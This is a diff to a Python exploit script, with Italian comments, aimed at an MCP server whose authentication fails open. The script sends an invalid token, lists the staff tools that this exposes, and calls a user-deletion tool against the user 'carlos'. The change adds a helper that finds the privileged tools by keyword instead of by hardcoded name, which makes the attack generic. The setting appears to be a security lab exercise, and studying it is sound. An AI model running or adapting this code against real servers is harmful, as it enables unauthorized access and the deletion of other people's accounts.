@@ -104,6 +104,43 @@ def rpc_tools_call(name, arguments, rid=3):
     }
 
 
+def find_tool(tools, keywords, required_params=None):
+    """Individua il tool più adatto cercando le keyword nel nome/descrizione e
+    verificando (se richiesto) che lo schema esponga certi parametri, invece di
+    fare affidamento su un nome di tool hardcoded.
+
+    tools: lista di oggetti tool da tools/list (ognuno con name/description/inputSchema).
+    keywords: termini (case-insensitive) da cercare in nome e descrizione.
+    required_params: parametri che lo schema del tool deve esporre, se indicati.
+    """
+    keywords = [k.lower() for k in keywords]
+    required_params = required_params or []
+    candidates = []
+    for t in tools:
+        name = (t.get("name") or "").lower()
+        desc = (t.get("description") or "").lower()
+        schema_params = set(
+            (t.get("inputSchema") or {}).get("properties", {}).keys()
+        )
+        if required_params and not set(required_params).issubset(schema_params):
+            continue
+        score = sum(2 for kw in keywords if kw in name) + sum(
+            1 for kw in keywords if kw in desc
+        )
+        if score > 0 or (required_params and not keywords):
+            candidates.append((score, t["name"]))
+    if not candidates:
+        raise RuntimeError(
+            f"Nessun tool trovato per keyword={keywords} required_params={required_params}"
+        )
+    candidates.sort(key=lambda c: c[0], reverse=True)
+    best_score = candidates[0][0]
+    best = sorted(name for score, name in candidates if score == best_score)
+    if len(best) > 1:
+        print(f"    [!] Più tool candidati a pari punteggio: {best} -> uso '{best[0]}'")
+    return best[0]
+
+
 INVALID_TOKEN = "invalidtoken123"
 
 
@@ -140,20 +177,32 @@ def main():
         print("[!] Il token invalido non è stato accettato — fail-open non confermato.")
         return
 
-    # Passo 3: enumerazione dei tool esposti con il token non valido.
-    _, tools = mcp(s, base, rpc_tools_list(), auth=INVALID_TOKEN)
-    names = [t["name"] for t in tools.get("result", {}).get("tools", [])]
+    # Passo 3: enumerazione dei tool esposti con il token non valido e individuazione
+    # dinamica di quelli riservati (niente nomi hardcoded).
+    _, tools_resp = mcp(s, base, rpc_tools_list(), auth=INVALID_TOKEN)
+    tools = tools_resp.get("result", {}).get("tools", [])
+    names = [t["name"] for t in tools]
     print(f"\n[+] Tool visibili col token invalido: {names}")
+
+    list_tool = None
+    try:
+        list_tool = find_tool(tools, ["list", "user"])
+    except RuntimeError:
+        pass
+    delete_tool = find_tool(
+        tools, ["delete", "remove", "user"], required_params=["username"]
+    )
     print(
-        "    -> compaiono i tool staff 'list_users' e 'delete_user': fail-open confermato."
+        f"    -> tool staff individuati: list='{list_tool}' delete='{delete_tool}' "
+        "-> fail-open confermato."
     )
 
     # Passo 4: rimozione dell'utente target tramite il tool riservato.
-    print("\n[*] delete_user(carlos) con il token INVALIDO ...")
+    print(f"\n[*] {delete_tool}(carlos) con il token INVALIDO ...")
     _, res = mcp(
         s,
         base,
-        rpc_tools_call("delete_user", {"username": "carlos"}, rid=4),
+        rpc_tools_call(delete_tool, {"username": "carlos"}, rid=4),
         auth=INVALID_TOKEN,
     )
     print(f"    risposta del tool: {tool_text(res)}")
